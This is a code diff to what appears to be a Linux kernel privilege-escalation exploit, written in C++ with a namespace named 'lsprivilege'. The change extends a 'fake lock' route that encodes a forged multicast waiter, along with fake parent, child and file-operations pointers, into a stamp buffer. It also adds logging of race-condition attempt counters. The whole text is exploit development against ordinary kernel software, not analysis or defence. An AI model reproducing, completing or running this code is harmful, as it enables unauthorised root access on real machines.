@@ -33,7 +33,6 @@ using namespace lsprivilege;
 
 namespace lsprivilege::route {
     route::RouteStatus do_kernel5_fake_lock_route(const memory::WriteRequest *request) {
-        (void) request;
         route::RouteStatus status = {.code = ROUTE_RETRYABLE};
         profile::MulticastWaiterLayout layout =
                 session::g_exploit_session.profile.multicast_layout();
@@ -54,11 +53,20 @@ namespace lsprivilege::route {
      * rejects an undersized buffer before any indexed write. */
     __extension__ unsigned char stamp[stamp_size]; // NOLINT(clang-analyzer-core.VLASize)
         memset(stamp, 0, sizeof(stamp));
-        if (!memory::encode_multicast_waiter(
+        const memory::PayloadWriteLayout write_layout = {
+            .parent = session::g_exploit_session.heap.current.fake_parent,
+            .right = session::g_exploit_session.heap.current.fake_right,
+            .left = session::g_exploit_session.heap.current.fake_left,
+            .fops = session::g_exploit_session.heap.current.fake_fops,
+        };
+        const bool encoded = memory::encode_compact_multicast_waiter(
             {reinterpret_cast<std::byte *>(stamp), stamp_size},
             static_cast<size_t>(*layout.waiter_offset), *layout.task_offset,
-            *layout.lock_offset,
-            (session::g_exploit_session.heap.current.fake_task), (session::g_exploit_session.heap.current.fake_lock))) {
+            *layout.lock_offset, *request, write_layout,
+            (session::g_exploit_session.heap.current.fake_task),
+            (session::g_exploit_session.heap.current.fake_lock),
+            kernel::FAKE_WAITER_PRIO);
+        if (!encoded) {
             status.step = 59;
             status.error_number = EOVERFLOW;
             status.userspace_clean = 1;
@@ -116,9 +124,13 @@ namespace lsprivilege::route {
         } else {
             status.code = ROUTE_FALLBACK_SAFE;
         }
-        pr_info("multicast route status=%d clean=%d/%d step=%d errno=%d\n",
+        pr_info("multicast route status=%d clean=%d/%d step=%d errno=%d "
+                "calls=%u success=%u go=%u\n",
                 status.code, status.userspace_clean, status.kernel_disarmed,
-                status.step, status.error_number);
+                status.step, status.error_number,
+                session::g_exploit_session.race.consumer_calls.load(),
+                session::g_exploit_session.race.consumer_success.load(),
+                session::g_exploit_session.race.consumer_go.load());
         return status;
     }
 
